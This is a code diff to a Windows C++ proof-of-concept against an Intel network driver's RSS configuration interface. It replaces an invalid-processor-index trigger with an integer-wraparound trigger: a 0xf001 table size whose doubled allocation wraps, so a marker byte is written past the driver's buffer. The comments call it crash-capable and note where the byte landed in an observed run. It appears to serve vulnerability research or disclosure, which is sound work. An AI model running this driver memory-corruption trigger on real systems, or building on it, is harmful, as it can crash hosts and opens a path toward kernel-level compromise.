@@ -1,14 +1,12 @@
-// MISFIRE: an invalid PROCESSOR_NUMBER returns index 0xFFFFFFFF, which the
-// Intel driver uses without checking before a fixed 0x80 byte store.
-#include "../common/intelpro.hpp"
+// ORIGAMI: the 16-bit RSS table size doubles for allocation, while the
+// original 16-bit size drives the copy. This is a one-byte boundary marker.
+#include "../../common/intelpro.hpp"
 
 #include <cwchar>
 
 int wmain(int argc, wchar_t** argv) {
-    const bool control = argc == 2 && std::wcscmp(argv[1], L"--control") == 0;
-    const bool trigger = argc == 2 && std::wcscmp(argv[1], L"--trigger") == 0;
-    if (!control && !trigger) {
-        std::puts("usage: misfire.exe --control|--trigger");
+    if (argc != 2 || std::wcscmp(argv[1], L"--trigger") != 0) {
+        std::puts("usage: origami.exe --trigger  (crash-capable)");
         return 2;
     }
     if (!intelpro::require_medium()) return 3;
@@ -18,9 +16,9 @@ int wmain(int argc, wchar_t** argv) {
     int result = 5;
     try {
         const auto baseline = intelpro::rss_baseline(device);
-        constexpr WORD table_size = 0x0200;
+        constexpr WORD table_size = 0xf001;
         constexpr DWORD table_offset = 0x28;
-        constexpr DWORD key_offset = table_offset + table_size;
+        const DWORD key_offset = table_offset + table_size;
         std::vector<BYTE> p(key_offset + 40);
         std::memcpy(p.data(), baseline.data(), 0x28);
         intelpro::write<WORD>(p, 4, 0x000b);
@@ -30,18 +28,18 @@ int wmain(int argc, wchar_t** argv) {
         intelpro::write<DWORD>(p, 0x18, key_offset);
         const DWORD old_key = intelpro::read<DWORD>(baseline, 0x18);
         std::memcpy(p.data() + key_offset, baseline.data() + old_key, 40);
-        // Valid control is four zero bytes. Trigger is {Group=0xFFFF,
-        // Number=0xFF, Reserved=0} in the first PROCESSOR_NUMBER entry.
-        intelpro::write<DWORD>(p, table_offset,
-                               trigger ? 0x00ffffffu : 0u);
-        std::printf("CASE|%s|table_size=0x0200|first_entry=0x%08lx\n",
-                    control ? "control" : "trigger",
-                    intelpro::read<DWORD>(p, table_offset));
+        // Complete PROCESSOR_NUMBER entries remain zero/valid. This trailing
+        // byte is outside them and landed at buffer+0xF000 in the observed run.
+        p[table_offset + table_size - 1] = 0x5a;
+
+        std::printf("TRIGGER|table=0x%04x|allocation_arg=0x%04x|last_byte=0x5a\n",
+                    table_size, static_cast<unsigned>((2u * table_size) & 0xffffu));
         std::fflush(stdout);
         const auto r = intelpro::set(device, intelpro::kRssOid, p);
         intelpro::print_result("SET_RETURN", r);
+        // The setter may have changed state even when its final status fails.
         const bool restored = intelpro::restore_rss(device, baseline);
-        result = control ? ((r.ok && r.status == 0 && restored) ? 0 : 6) : 7;
+        result = r.ok && restored ? 0 : 6;
     } catch (const std::exception& e) {
         std::printf("ERROR|%s\n", e.what());
     }
